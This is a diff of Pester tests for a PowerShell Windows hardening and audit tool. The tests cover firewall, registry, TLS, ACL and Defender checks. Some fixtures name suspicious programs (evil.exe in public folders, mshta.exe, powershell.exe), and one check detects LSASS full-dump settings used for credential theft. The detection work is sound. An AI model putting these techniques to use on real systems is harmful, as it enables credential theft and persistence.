@@ -535,15 +535,19 @@ Describe 'Firewall rules in a group of Windows' {
     It 'takes a rule for <Program> in the group <Group> for one of Windows: <Want>' -ForEach @(
         @{ Group = '@FirewallAPI.dll,-32752'; Program = 'C:\Windows\System32\svchost.exe'; Want = $true }
         @{ Group = '@FirewallAPI.dll,-32752'; Program = 'System'; Want = $true }
-        @{ Group = '@FirewallAPI.dll,-32752'; Program = 'Any'; Want = $true }
-        @{ Group = '@FirewallAPI.dll,-32752'; Program = ''; Want = $true }
+        @{ Group = '@FirewallAPI.dll,-32752'; Program = 'Any'; Tied = $true; Want = $true }
+        @{ Group = '@FirewallAPI.dll,-32752'; Program = ''; Tied = $true; Want = $true }
+        @{ Group = '@FirewallAPI.dll,-32752'; Program = 'Any'; Want = $false }
+        @{ Group = '@FirewallAPI.dll,-32752'; Program = ''; Want = $false }
+        @{ Group = '@FirewallAPI.dll,-32752'; Program = 'C:\Windows\System32\mshta.exe'; Want = $false }
+        @{ Group = '@FirewallAPI.dll,-32752'; Program = 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'; Want = $false }
         @{ Group = '@FirewallAPI.dll,-32752'; Program = 'C:\Users\Public\evil.exe'; Want = $false }
         @{ Group = '@FirewallAPI.dll,-32752'; Program = 'C:\Windows\Temp\evil.exe'; Want = $false }
         @{ Group = '@FirewallAPI.dll,-32752'; Program = 'C:\Program Files\Windows Media Player\wmplayer.exe'; Want = $false }
         @{ Group = 'Vendor'; Program = 'C:\Windows\System32\svchost.exe'; Want = $false }
         @{ Group = ''; Program = ''; Want = $false }
     ) {
-        Test-PlStockFwRule -Group $Group -Program $Program | Should -Be $Want
+        Test-PlStockFwRule -Group $Group -Program $Program -Tied ([bool]$Tied) | Should -Be $Want
     }
     It 'lists the rule of a program in a public folder, and not that of a signed one under Program Files' {
         foreach ($c in @('Get-SmbShare', 'Get-NetFirewallRule', 'Get-NetFirewallApplicationFilter', 'Get-NetFirewallPortFilter', 'Get-NetFirewallAddressFilter', 'Get-NetTCPConnection', 'Get-NetUDPEndpoint')) {
@@ -1651,9 +1655,15 @@ Describe 'What a value that is not set means (1.34.0)' {
             [pscustomobject]@{ Exists = $false; KeyExists = $false; Type = ''; Data = $null }
         }
         $c = Get-PlCheckById 'RA-RDPTLS'
-        $rows = (Invoke-PlCheck -Check ([pscustomobject]@{ id = $c.id; title = $c.title; cat = $c.cat; severity = $c.severity; targets = $c.targets }) -Inventory $null).Targets
-        $rows[0].DefaultState | Should -Be 'Unknown'
-        $rows[1].DefaultState | Should -Be 'Default'
+        # The build decides (1.35.0, R-466): Windows 11 24H2 comes with SecurityLayer 2, an older one with 1, where Setup may
+        # have written the 2. Before, the test read the build of the PC it ran on.
+        foreach ($os in @(@{ Build = 22631; Want = 'Unknown' }, @{ Build = 26100; Want = 'Default' })) {
+            $script:FakeOs = (Get-PlOsInfo).PSObject.Copy(); $script:FakeOs.Build = $os.Build
+            Mock Get-PlOsInfo { $script:FakeOs }
+            $rows = (Invoke-PlCheck -Check ([pscustomobject]@{ id = $c.id; title = $c.title; cat = $c.cat; severity = $c.severity; targets = $c.targets }) -Inventory $null).Targets
+            $rows[0].DefaultState | Should -Be $os.Want -Because ('build ' + $os.Build)
+            $rows[1].DefaultState | Should -Be 'Default'
+        }
     }
     It 'reads a DWORD of 0x80000000 or more as the large number it is' {
         $t = [pscustomobject]@{ kind = 'Registry'; path = 'HKLM\SOFTWARE\x'; name = 'v'; type = 'DWord'; rec = 1024; cmp = 'ge' }
@@ -2302,5 +2312,1091 @@ Describe 'Drawing the window on the Basic Display driver (1.34.0)' {
             Test-PlMotion | Should -BeFalse
         }
         finally { [System.Windows.Media.RenderOptions]::ProcessRenderMode = $was }
+    }
+}
+
+Describe 'Checks that passed or failed wrongly, found by asking for proof (1.35.0)' {
+    BeforeAll {
+        # Judges a check with made-up registry values: "path|name" = data. Everything else is not set.
+        function script:Invoke-WithValues([string]$Id, [hashtable]$Values, [int]$Build = 26300) {
+            $script:Vals = @{}
+            foreach ($k in $Values.Keys) { $script:Vals[$k.ToLowerInvariant()] = $Values[$k] }
+            Clear-PlCache
+            # The real Windows of this PC, with the build under test.
+            $script:FakeOs = (Get-PlOsInfo).PSObject.Copy(); $script:FakeOs.Build = $Build
+            Mock Get-PlOsInfo { $script:FakeOs }
+            Mock Get-PlRegState {
+                $k = ($Path + '|' + $Name).ToLowerInvariant()
+                if ($script:Vals.ContainsKey($k)) {
+                    if ([string]$script:Vals[$k] -eq 'DENIED') { throw [System.Security.SecurityException]::new('Requested registry access is not allowed.') }
+                    $d = $script:Vals[$k]; $t = 'DWord'; if ($d -is [string]) { $t = 'String' }
+                    return [pscustomobject]@{ Exists = $true; Data = $d; Type = $t; KeyExists = $true }
+                }
+                [pscustomobject]@{ Exists = $false; Data = $null; Type = $null; KeyExists = $false }
+            }
+            Invoke-PlCheck -Check (Get-PlCheckById $Id) -Inventory $null
+        }
+        # What a registry value that is set to this data is judged as.
+        function script:Get-Judged($Target, $Data) { Test-PlTargetPass -Target $Target -State ([pscustomobject]@{ Exists = $true; Type = [string]$Target.type; Data = $Data }) }
+        $script:Wsh = 'HKLM\SOFTWARE\Microsoft\Windows Script Host\Settings|'
+        $script:Wsh32 = 'HKLM\SOFTWARE\WOW6432Node\Microsoft\Windows Script Host\Settings|'
+        $script:Clfs = 'HKLM\SYSTEM\CurrentControlSet\Services\CLFS\Authentication|Mode'
+        $script:Teredo = 'HKLM\SYSTEM\CurrentControlSet\Services\iphlpsvc\Teredo|Type'
+        $script:TeredoPol = 'HKLM\SOFTWARE\Policies\Microsoft\Windows\TCPIP\v6Transition|Teredo_State'
+    }
+    It 'fails EXEC-WSH while a user can turn the script host on again' {
+        $on = @{ ($script:Wsh + 'Enabled') = 0; ($script:Wsh32 + 'Enabled') = 0 }
+        (Invoke-WithValues 'EXEC-WSH' $on).Status | Should -Be 'Fail' -Because 'HKCU Enabled = 1 wins over HKLM Enabled = 0'
+        $on[$script:Wsh + 'IgnoreUserSettings'] = 1
+        (Invoke-WithValues 'EXEC-WSH' $on).Status | Should -Be 'Fail' -Because 'the 32-bit host has a key of its own'
+        $on[$script:Wsh32 + 'IgnoreUserSettings'] = 1
+        (Invoke-WithValues 'EXEC-WSH' $on).Status | Should -Be 'Pass'
+    }
+    It 'reads whether common log files are really checked: Mode <Mode> gives <Want>' -ForEach @(
+        @{ Mode = 0; Want = 'Pass' }, @{ Mode = 1; Want = 'Pass' }, @{ Mode = 2; Want = 'Fail' }, @{ Mode = 3; Want = 'Warn' }
+        @{ Mode = 7; Want = 'Warn' }, @{ Mode = 'DENIED'; Want = 'NeedsAdmin' }, @{ Mode = $null; Want = 'Warn' }
+    ) {
+        $v = @{}; if ($null -ne $Mode) { $v[$script:Clfs] = $Mode }
+        (Invoke-WithValues 'PLAT-CLFS' $v).Status | Should -Be $Want
+    }
+    It 'never reads anything but Mode from the key with the secret' {
+        $script:Read = New-Object System.Collections.Generic.List[string]
+        Mock Get-PlRegState { $script:Read.Add($Path + '|' + $Name); [pscustomobject]@{ Exists = $true; Data = 1; Type = 'DWord'; KeyExists = $true } }
+        [void](Get-PlClfsRuntime -Check $null)
+        $script:Read -join ';' | Should -BeExactly $script:Clfs
+    }
+    It 'takes Teredo as off by default since 1803, and sees when a program turned it on' {
+        (Invoke-WithValues 'NET-TEREDO' @{}).Status | Should -Be 'Pass'
+        (Invoke-WithValues 'NET-TEREDO' @{} 16299).Status | Should -Be 'Fail' -Because 'it was a client by default before 17134'
+        (Invoke-WithValues 'NET-TEREDO' @{ $script:Teredo = 4 }).Status | Should -Be 'Pass'
+        (Invoke-WithValues 'NET-TEREDO' @{ $script:Teredo = 1 }).Status | Should -Be 'Fail'
+        (Invoke-WithValues 'NET-TEREDO' @{ $script:Teredo = 1; $script:TeredoPol = 'Disabled' }).Status | Should -Be 'Pass'
+        (Invoke-WithValues 'NET-TEREDO' @{ $script:TeredoPol = 'Default' }).Status | Should -Be 'Pass'
+        (Invoke-WithValues 'NET-TEREDO' @{ $script:TeredoPol = 'Client' }).Status | Should -Be 'Fail'
+    }
+    It 'lets the mDNS policy decide over the local value' {
+        $pol = 'HKLM\SOFTWARE\Policies\Microsoft\Windows NT\DNSClient|EnableMDNS'; $loc = 'HKLM\SYSTEM\CurrentControlSet\Services\Dnscache\Parameters|EnableMDNS'
+        (Invoke-WithValues 'NET-MDNS' @{}).Status | Should -Be 'Fail'
+        (Invoke-WithValues 'NET-MDNS' @{ $loc = 0 }).Status | Should -Be 'Pass'
+        (Invoke-WithValues 'NET-MDNS' @{ $pol = 0 }).Status | Should -Be 'Pass'
+        (Invoke-WithValues 'NET-MDNS' @{ $pol = 1; $loc = 0 }).Status | Should -Be 'Fail'
+    }
+    It 'wants the public profile on and blocking before it calls it shielded' {
+        $t = @((Get-PlCheckById 'FW-PUBLICSHIELD').targets | ForEach-Object { '{0} {1} {2}' -f $_.profile, $_.prop, $_.rec })
+        $t -join ';' | Should -BeExactly 'Public AllowInboundRules False;Public DefaultInboundAction Block;Public Enabled True'
+    }
+    It 'knows the print service that Windows itself lets impersonate, and no other restricted service' {
+        $spool = 'S-1-5-99-216390572-1995538116-3857911515-2404958512-2623887229'
+        $script:Pl.IsAdmin = $true
+        $script:Grant = '*S-1-5-6,*S-1-5-32-544,*S-1-5-19,*S-1-5-20,*' + $spool
+        Mock Get-PlSecPolTable { $m = New-PlMap; $r = New-PlMap; $r['SeImpersonatePrivilege'] = $script:Grant; $m['Privilege Rights'] = $r; $m }
+        (Test-PlUserRights -Check $null -Inventory $null).Status | Should -Be 'Pass'
+        $script:Grant = '*S-1-5-99-1-2-3-4-5'
+        (Test-PlUserRights -Check $null -Inventory $null).Status | Should -Be 'Warn'
+    }
+    It 'passes a PC that is stricter than the baseline: <Id> <Value>' -ForEach @(
+        @{ Id = 'MSB-10505'; Value = 1 }, @{ Id = 'MSB-10519'; Value = 1 }, @{ Id = 'MSB-10533'; Value = 1 }, @{ Id = 'MSB-10841'; Value = 196608 }
+        @{ Id = 'MSB-10845'; Value = 3 }, @{ Id = 'MSB-10854'; Value = 0 }, @{ Id = 'MSB-10904'; Value = 0 }, @{ Id = 'MSB-11058'; Value = 1 }, @{ Id = 'MSB-10701'; Value = 1 }
+    ) {
+        $t = @((Get-PlCheckById $Id).targets)[0]
+        (Get-Judged $t $Value) | Should -Be 'Pass'
+        (Get-Judged $t $t.rec) | Should -Be 'Pass'
+        (Get-Judged $t 77) | Should -Be 'Fail'
+    }
+    It 'wants credentials, not a click, for Administrator protection' {
+        $t = @((Get-PlCheckById 'MSB-10232').targets)[0]
+        (Get-Judged $t 1) | Should -Be 'Pass'
+        (Get-Judged $t 2) | Should -Be 'Fail'
+    }
+    It 'takes a value that Microsoft removes as done when it is not there' {
+        $k = 'HKLM\Software\Policies\Microsoft\Windows\PowerShell\ScriptBlockLogging|EnableScriptBlockInvocationLogging'
+        (Invoke-WithValues 'MSB-11006' @{}).Status | Should -Be 'Pass'
+        (Invoke-WithValues 'MSB-11006' @{ $k = 0 }).Status | Should -Be 'Pass'
+        (Invoke-WithValues 'MSB-11006' @{ $k = 1 }).Status | Should -Be 'Fail'
+    }
+    It 'judges settings of a domain in a domain only: <Id>' -ForEach @(
+        @{ Id = 'MSB-10202' }, @{ Id = 'MSB-10203' }, @{ Id = 'MSB-10204' }, @{ Id = 'MSB-10205' }, @{ Id = 'MSB-10207' }
+        @{ Id = 'MSB-10652' }, @{ Id = 'MSB-10655' }, @{ Id = 'MSB-10686' }, @{ Id = 'MSB-10687' }
+    ) {
+        $script:FakeOs = (Get-PlOsInfo).PSObject.Copy(); $script:FakeOs.DomainJoined = $false; $script:FakeOs.Family = 'Enterprise'
+        Mock Get-PlOsInfo { $script:FakeOs }
+        (Test-PlApplies -Check (Get-PlCheckById $Id)).Applies | Should -BeFalse
+        $script:FakeOs.DomainJoined = $true
+        (Test-PlApplies -Check (Get-PlCheckById $Id)).Applies | Should -BeTrue
+    }
+    It 'keeps the settings of the KDC on a PC, as Windows 11 has one of its own' {
+        foreach ($i in 10730..10734) { Get-PlField (Get-PlField (Get-PlCheckById "MSB-$i") 'applies') 'service' $null | Should -BeNullOrEmpty }
+        Get-PlField (Get-PlField (Get-PlCheckById 'MSB-10702') 'applies') 'service' $null | Should -BeExactly 'NTDS'
+    }
+    It 'judges what is not Defender Antivirus beside another antivirus too: <Id>' -ForEach @(
+        @{ Id = 'MSB-11040' }, @{ Id = 'MSB-11041' }, @{ Id = 'MSB-11042' }, @{ Id = 'MSB-11043' }, @{ Id = 'MSB-11069' }
+    ) {
+        Get-PlField (Get-PlField (Get-PlCheckById $Id) 'applies') 'defender' $null | Should -BeNullOrEmpty
+    }
+    It 'says for each such baseline item that it counts after a restart' {
+        foreach ($i in 10621, 10622, 10672, 10673, 10674, 10697, 10698, 10714) { [bool](Get-PlCheckById "MSB-$i").reboot | Should -BeTrue -Because "MSB-$i" }
+    }
+    It 'knows the update that brought a setting: <Id> on <Build>.<Ubr>' -ForEach @(
+        @{ Id = 'NET-TDI'; Build = 26100; Ubr = 8874; Ok = $false }, @{ Id = 'NET-TDI'; Build = 26100; Ubr = 8875; Ok = $true }, @{ Id = 'NET-TDI'; Build = 26300; Ubr = 1; Ok = $true }
+        @{ Id = 'NET-WPRANK'; Build = 26200; Ubr = 8736; Ok = $false }, @{ Id = 'NET-WPRANK'; Build = 26200; Ubr = 8737; Ok = $true }
+        @{ Id = 'NET-IPPCERT'; Build = 26100; Ubr = 3322; Ok = $false }, @{ Id = 'NET-IPPCERT'; Build = 26200; Ubr = 1; Ok = $true }
+        @{ Id = 'RA-RDPLOCKDISC'; Build = 19045; Ubr = 4528; Ok = $false }, @{ Id = 'RA-RDPLOCKDISC'; Build = 19045; Ubr = 4529; Ok = $true }
+        @{ Id = 'EXEC-IE11'; Build = 17763; Ubr = 1728; Ok = $true }, @{ Id = 'EXEC-IE11'; Build = 17763; Ubr = 1727; Ok = $false }, @{ Id = 'EXEC-IE11'; Build = 19045; Ubr = 1; Ok = $true }
+        @{ Id = 'LOCK-SHELLEXT'; Build = 22631; Ubr = 1; Ok = $true }, @{ Id = 'LOCK-SHELLEXT'; Build = 26100; Ubr = 1; Ok = $false }
+    ) {
+        $script:FakeOs = (Get-PlOsInfo).PSObject.Copy(); $script:FakeOs.Build = $Build; $script:FakeOs.Ubr = $Ubr; $script:FakeOs.Family = 'Enterprise'
+        Mock Get-PlOsInfo { $script:FakeOs }
+        (Test-PlApplies -Check (Get-PlCheckById $Id)).Applies | Should -Be $Ok
+    }
+    It 'names the day of the update for the release that got it later' {
+        $c = (Get-PlCheckById 'RA-RDPLOCKDISC').applies.minUpdate
+        (Test-PlMinUpdate -Condition $c -Build 19045 -Ubr 1).Reason | Should -Match '2024-06-11'
+        (Test-PlMinUpdate -Condition $c -Build 22631 -Ubr 1).Reason | Should -Match '2024-05-14'
+    }
+    It 'takes EnableCertPaddingCheck under any type, and still warns about other settings' {
+        $t = @((Get-PlCheckById 'EXEC-CERTPAD').targets)[0]
+        $s = [pscustomobject]@{ Exists = $true; Type = 'String'; Data = '1' }
+        Test-PlTargetPass -Target $t -State $s | Should -Be 'Pass'
+        Test-PlTargetPass -Target @((Get-PlCheckById 'PLAT-SEHOP').targets)[0] -State ([pscustomobject]@{ Exists = $true; Type = 'String'; Data = '0' }) | Should -Be 'Warn'
+    }
+    It 'passes a TLS version that is switched off, with or without DisabledByDefault' {
+        $v = @{}
+        foreach ($p in 'TLS 1.0', 'TLS 1.1') { foreach ($s in 'Client', 'Server') { $v["HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\SCHANNEL\Protocols\$p\$s|Enabled"] = 0 } }
+        (Invoke-WithValues 'NET-TLSLEGACY' $v).Status | Should -Be 'Pass'
+        $v['HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\SCHANNEL\Protocols\TLS 1.0\Client|Enabled'] = 1
+        (Invoke-WithValues 'NET-TLSLEGACY' $v).Status | Should -Be 'Fail'
+        (Invoke-WithValues 'NET-TLSLEGACY' @{}).Status | Should -Be 'Fail'
+    }
+    It 'takes the default of remote SAM written out, and not the audit-only mode' {
+        $k = 'HKLM\SYSTEM\CurrentControlSet\Control\Lsa|'
+        (Invoke-WithValues 'NET-REMOTESAM' @{ ($k + 'RestrictRemoteSAM') = 'O:SYG:SYD:(A;;RC;;;BA)' }).Status | Should -Be 'Pass'
+        (Invoke-WithValues 'NET-REMOTESAM' @{ ($k + 'RestrictRemoteSAM') = 'O:BAG:BAD:(A;;RC;;;WD)' }).Status | Should -Be 'Fail'
+        (Invoke-WithValues 'NET-REMOTESAM' @{ ($k + 'RestrictRemoteSamAuditOnlyMode') = 1 }).Status | Should -Be 'Fail'
+        (Invoke-WithValues 'NET-REMOTESAM' @{}).Status | Should -Be 'Pass'
+    }
+    It 'wants SEHOP written, as 32-bit programs do not have it by default' {
+        (Invoke-WithValues 'PLAT-SEHOP' @{}).Status | Should -Be 'Fail'
+        (Invoke-WithValues 'PLAT-SEHOP' @{ 'HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\kernel|DisableExceptionChainValidation' = 0 }).Status | Should -Be 'Pass'
+    }
+    It 'reads the policy for developer mode as well' {
+        $pol = 'HKLM\SOFTWARE\Policies\Microsoft\Windows\Appx|AllowDevelopmentWithoutDevLicense'; $loc = 'HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\AppModelUnlock|AllowDevelopmentWithoutDevLicense'
+        (Invoke-WithValues 'PRIV-DEVMODE' @{}).Status | Should -Be 'Pass'
+        (Invoke-WithValues 'PRIV-DEVMODE' @{ $pol = 1 }).Status | Should -Be 'Fail'
+        (Invoke-WithValues 'PRIV-DEVMODE' @{ $pol = 0; $loc = 1 }).Status | Should -Be 'Pass'
+        (Invoke-WithValues 'PRIV-DEVMODE' @{ $loc = 1 }).Status | Should -Be 'Fail'
+    }
+    It 'counts Pro for Workstations among the editions that block guest logons' {
+        $script:FakeOs = (Get-PlOsInfo).PSObject.Copy(); $script:FakeOs.Build = 19045; $script:FakeOs.EditionId = 'ProfessionalWorkstation'
+        Mock Get-PlOsInfo { $script:FakeOs }
+        Mock Get-PlSmbState { [pscustomobject]@{ Exists = $true; Value = $false } }
+        Get-PlSmbGuestLocal | Should -Be 0
+        $script:FakeOs.EditionId = 'Professional'
+        Get-PlSmbGuestLocal | Should -BeNullOrEmpty
+        $script:FakeOs.EditionId = 'ProfessionalWorkstation'
+        Mock Get-PlSmbState { [pscustomobject]@{ Exists = $true; Value = $true } }
+        Get-PlSmbGuestLocal | Should -Be 1
+    }
+    It 'asks for both rights before it calls local accounts shut out' {
+        Mock Get-PlSecPolTable { $m = New-PlMap; $r = New-PlMap; foreach ($k in $script:Rights.Keys) { $r[$k] = $script:Rights[$k] }; $m['Privilege Rights'] = $r; $m }
+        $script:Rights = @{ SeDenyNetworkLogonRight = '*S-1-5-114' }
+        $r = Test-PlDenyNetworkLocal -Check $null -Inventory $null
+        $r.Status | Should -Be 'Fail'
+        $r.Current | Should -Match 'Remote Desktop'
+        $script:Rights = @{ SeDenyNetworkLogonRight = '*S-1-5-114'; SeDenyRemoteInteractiveLogonRight = '*S-1-5-113' }
+        (Test-PlDenyNetworkLocal -Check $null -Inventory $null).Status | Should -Be 'Pass'
+    }
+    It 'knows the Office that does not follow policies: <Ids>' -ForEach @(
+        @{ Ids = 'O365BusinessRetail'; Want = $false }, @{ Ids = 'O365ProPlusRetail'; Want = $true }, @{ Ids = 'O365BusinessRetail,VisioProRetail'; Want = $true }, @{ Ids = ''; Want = $true }
+    ) {
+        Mock Test-PlOfficeInstalled { $true }
+        $script:Ids = $Ids
+        Mock Get-PlRegValue { $script:Ids }
+        Test-PlOfficePolicies | Should -Be $Want
+    }
+    It 'warns when the user has a program of their own for script files' {
+        $c = Get-PlCheckById 'EXEC-SCRIPTASSOC'
+        $script:Mine = @{}
+        Mock Get-PlRegState { if ($script:Mine.ContainsKey($Path)) { return [pscustomobject]@{ Exists = $true; Data = $script:Mine[$Path]; Type = 'String' } }; [pscustomobject]@{ Exists = $false; Data = $null; Type = $null } }
+        (Get-PlScriptAssocUser -Check $c).Status | Should -Be 'Pass'
+        $script:Mine = @{ 'HKCU\Software\Classes\VBSFile\Shell\Open\Command' = 'wscript.exe "%1"' }
+        (Get-PlScriptAssocUser -Check $c).Status | Should -Be 'Warn'
+        $script:Mine = @{ 'HKCU\Software\Classes\.js' = 'mytool' }
+        (Get-PlScriptAssocUser -Check $c).Detail | Should -Match '\.js opens as mytool'
+        $script:Mine = @{ 'HKCU\Software\Classes\.js' = 'JSFile'; 'HKCU\Software\Classes\JSFile\Shell\Open\Command' = '%SystemRoot%\System32\notepad.exe "%1"' }
+        (Get-PlScriptAssocUser -Check $c).Status | Should -Be 'Pass'
+    }
+    It 'does not call Defender open when configuration protection has taken over' {
+        Mock Get-PlMpStatus { [pscustomobject]@{ IsTamperProtected = $false; TamperProtectionSource = 'ATP'; ControlledConfigurationState = $script:Cc } }
+        $script:Cc = 'Enabled'
+        (Test-PlTamperProtection -Check $null -Inventory $null).Status | Should -Be 'Info'
+        foreach ($v in '', 'Disabled', '0', 'NotConfigured') { $script:Cc = $v; (Test-PlTamperProtection -Check $null -Inventory $null).Status | Should -Be 'Fail' -Because "'$v'" }
+    }
+    It 'says that a Sysmon that never started is not running' {
+        Mock Get-PlServiceTable { @{ SYSMON64 = [pscustomobject]@{ Name = 'Sysmon64'; State = $script:SysState } } }
+        $script:SysState = 'Stopped'; (Test-PlSysmon -Check $null -Inventory $null).Current | Should -Match '^Installed, not running'
+        $script:SysState = 'Running'; (Test-PlSysmon -Check $null -Inventory $null).Current | Should -Match '^Present'
+    }
+    It 'sees a full dump that is asked for by flags' {
+        $w = 'HKLM\SOFTWARE\Microsoft\Windows\Windows Error Reporting\LocalDumps|'
+        Mock Test-PlRegKey { $false }
+        Mock Find-PlLsassDumpFile { return }
+        (Invoke-WithValues 'CRED-LSADUMP' @{ ($w + 'DumpType') = 0; ($w + 'CustomDumpFlags') = 2 }).Status | Should -Be 'Warn'
+        (Invoke-WithValues 'CRED-LSADUMP' @{ ($w + 'DumpType') = 0; ($w + 'CustomDumpFlags') = 1 }).Status | Should -Be 'Pass'
+        (Invoke-WithValues 'CRED-LSADUMP' @{ ($w + 'DumpType') = 2 }).Status | Should -Be 'Warn'
+    }
+}
+
+Describe 'The IP protocol settings (NetProto, 1.35.0)' {
+    BeforeEach {
+        # The key Tcpip\Parameters as this test sees it. Without these two the test would write to the PC it runs on.
+        $script:Tcp = @{}
+        Mock Get-PlRegState { if ($script:Tcp.ContainsKey($Name)) { return [pscustomobject]@{ Exists = $true; KeyExists = $true; Type = 'DWord'; Data = $script:Tcp[$Name] } }; return [pscustomobject]@{ Exists = $false; KeyExists = $true; Type = $null; Data = $null } }
+        Mock Set-PlRegState { if ([bool](Get-PlField $Desired 'Exists' $true)) { $script:Tcp[$Name] = Get-PlField $Desired 'Data' } else { $script:Tcp.Remove($Name) } }
+    }
+    It 'leaves the stored IPv4 setting as it was, <Case>' -ForEach @(
+        # As Windows 11 26H2 does it (R-564): the cmdlet fails where nothing is stored, and writes four values where it works.
+        @{ Case = 'where nothing is stored'; Tcp = @{}; Fails = $false }
+        @{ Case = 'where one is stored'; Tcp = @{ DisableIPSourceRouting = 1 }; Fails = $false }
+        @{ Case = 'when the cmdlet fails'; Tcp = @{ EnableICMPRedirect = 0 }; Fails = $true }
+    ) {
+        $script:Tcp = $Tcp.Clone(); $script:Fails = $Fails; $script:Run = ''
+        Mock Set-NetIPv4Protocol {
+            if ($script:Fails -or $script:Tcp['DisableIPSourceRouting'] -ne 2) { throw 'Element not found.' }
+            $script:Run = [string]$SourceRoutingBehavior
+            $script:Tcp['IPAutoconfigurationMask'] = 'x'; $script:Tcp['IPAutoconfigurationSubnet'] = 'x'
+        }
+        $do = { Set-PlNetProtoState -Family 'IPv4' -Prop 'SourceRoutingBehavior' -Desired ([pscustomobject]@{ Exists = $true; Value = 'Drop' }) }
+        if ($Fails) { $do | Should -Throw 'Element not found.' } else { & $do; $script:Run | Should -BeExactly 'Drop' }
+        $script:Tcp.Count | Should -Be $Tcp.Count
+        foreach ($k in $Tcp.Keys) { $script:Tcp[$k] | Should -Be $Tcp[$k] }
+    }
+    It 'writes only the two settings and the values Microsoft documents' {
+        Mock Set-NetIPv6Protocol { $script:Wrote = 'v6 ' + $SourceRoutingBehavior + $IcmpRedirects }
+        Mock Set-NetIPv4Protocol { $script:Wrote = 'v4 ' + $SourceRoutingBehavior + $IcmpRedirects }
+        Set-PlNetProtoState -Family 'IPv6' -Prop 'SourceRoutingBehavior' -Desired ([pscustomobject]@{ Exists = $true; Value = 'Drop' })
+        $script:Wrote | Should -BeExactly 'v6 Drop'
+        Set-PlNetProtoState -Family 'IPv4' -Prop 'IcmpRedirects' -Desired ([pscustomobject]@{ Exists = $true; Value = 'Disabled' })
+        $script:Wrote | Should -BeExactly 'v4 Disabled'
+        $script:Tcp.Count | Should -Be 0
+        { Set-PlNetProtoState -Family 'IPv4' -Prop 'IcmpRedirects' -Desired ([pscustomobject]@{ Value = 'Drop' }) } | Should -Throw
+        { Set-PlNetProtoState -Family 'IPv4' -Prop 'DefaultHopLimit' -Desired ([pscustomobject]@{ Value = '1' }) } | Should -Throw
+        { Set-PlNetProtoState -Family 'IPX' -Prop 'IcmpRedirects' -Desired ([pscustomobject]@{ Value = 'Disabled' }) } | Should -Throw
+    }
+    It 'reads the running protocol, and reads it again after a change' {
+        $script:Now = 'DontForward'
+        Mock Get-NetIPv6Protocol { [pscustomobject]@{ SourceRoutingBehavior = $script:Now } }
+        Clear-PlCache
+        $t = @((Get-PlCheckById 'NET-SRCROUTE').targets | Where-Object { $_.kind -eq 'NetProto' -and $_.family -eq 'IPv6' })[0]
+        (Get-PlTargetState $t).Value | Should -BeExactly 'DontForward'
+        Test-PlTargetPass -Target $t -State (Get-PlTargetState $t) | Should -Be 'Fail'
+        $script:Now = 'Drop'
+        Clear-PlCache -Kind 'NetProto'
+        Test-PlTargetPass -Target $t -State (Get-PlTargetState $t) | Should -Be 'Pass'
+        Get-PlTargetKey $t | Should -BeExactly 'NetProto|IPV6|SOURCEROUTINGBEHAVIOR'
+        Get-PlTargetLabel $t | Should -BeExactly 'IPv6 protocol SourceRoutingBehavior'
+    }
+}
+
+Describe 'Gaps in the scan, found by the second review (1.35.0)' {
+    BeforeAll {
+        function New-TestAcl {
+            # Permissions of a file: SID = right, and who owns it.
+            param([hashtable]$Allow, [string]$Owner = 'S-1-5-32-544')
+            $a = New-Object System.Security.AccessControl.FileSecurity
+            foreach ($s in $Allow.Keys) { $a.AddAccessRule((New-Object System.Security.AccessControl.FileSystemAccessRule((New-Object System.Security.Principal.SecurityIdentifier($s)), $Allow[$s], 'Allow'))) }
+            $a.SetOwner((New-Object System.Security.Principal.SecurityIdentifier($Owner)))
+            $a
+        }
+    }
+    It 'calls a file writable that <Who> may change: <Want>' -ForEach @(
+        @{ Who = 'S-1-5-32-545'; Want = $true }, @{ Who = 'S-1-5-113'; Want = $true }, @{ Who = 'S-1-5-2'; Want = $true }, @{ Who = 'S-1-5-14'; Want = $true }
+        @{ Who = 'S-1-5-32-555'; Want = $true }, @{ Who = 'S-1-15-2-1'; Want = $true }, @{ Who = 'S-1-5-21-1-2-3-513'; Want = $true }, @{ Who = 'S-1-5-21-1-2-3-1001'; Want = $true }
+        @{ Who = 'S-1-5-21-1-2-3-1002'; Want = $false }, @{ Who = 'S-1-5-21-9-9-9-1001'; Want = $false }, @{ Who = 'S-1-5-32-544'; Want = $false }, @{ Who = 'S-1-5-18'; Want = $false }, @{ Who = 'S-1-5-19'; Want = $false }
+    ) {
+        Mock Get-PlLocalUserTable { [pscustomobject]@{ Name = 'bob'; SID = 'S-1-5-21-1-2-3-1001'; Disabled = $false }; [pscustomobject]@{ Name = 'boss'; SID = 'S-1-5-21-1-2-3-1002'; Disabled = $false } }
+        Mock Get-PlAdminGroupMembers { [pscustomobject]@{ Name = 'boss'; Path = ('WinNT://WORKGROUP/' + $env:COMPUTERNAME + '/boss') } }
+        $script:Acl = New-TestAcl -Allow @{ $Who = 'Modify' }
+        Mock Get-Acl { $script:Acl }
+        Clear-PlCache
+        Test-PlUserWritableCore -Path 'C:\x\service.exe' | Should -Be $Want
+        $script:Acl = New-TestAcl -Allow @{ $Who = 'ReadAndExecute' }
+        Test-PlUserWritableCore -Path 'C:\x\service.exe' | Should -BeFalse
+    }
+    It 'counts the owner of a file, unless the file names the rights of its owner' {
+        Mock Get-PlLocalUserTable { [pscustomobject]@{ Name = 'bob'; SID = 'S-1-5-21-1-2-3-1001'; Disabled = $false } }
+        Mock Get-PlAdminGroupMembers { [pscustomobject]@{ Name = 'boss'; Path = ('WinNT://WORKGROUP/' + $env:COMPUTERNAME + '/boss') } }
+        Mock Get-Acl { $script:Acl }
+        Clear-PlCache
+        $script:Acl = New-TestAcl -Allow @{ 'S-1-5-32-545' = 'ReadAndExecute' } -Owner 'S-1-5-21-1-2-3-1001'
+        Test-PlUserWritableCore -Path 'C:\x\service.exe' | Should -BeTrue
+        $script:Acl = New-TestAcl -Allow @{ 'S-1-5-32-545' = 'ReadAndExecute'; 'S-1-3-4' = 'ReadAndExecute' } -Owner 'S-1-5-21-1-2-3-1001'
+        Test-PlUserWritableCore -Path 'C:\x\service.exe' | Should -BeFalse
+    }
+    It 'rates the exclusion <Kind> <Value> as broad: <Want>' -ForEach @(
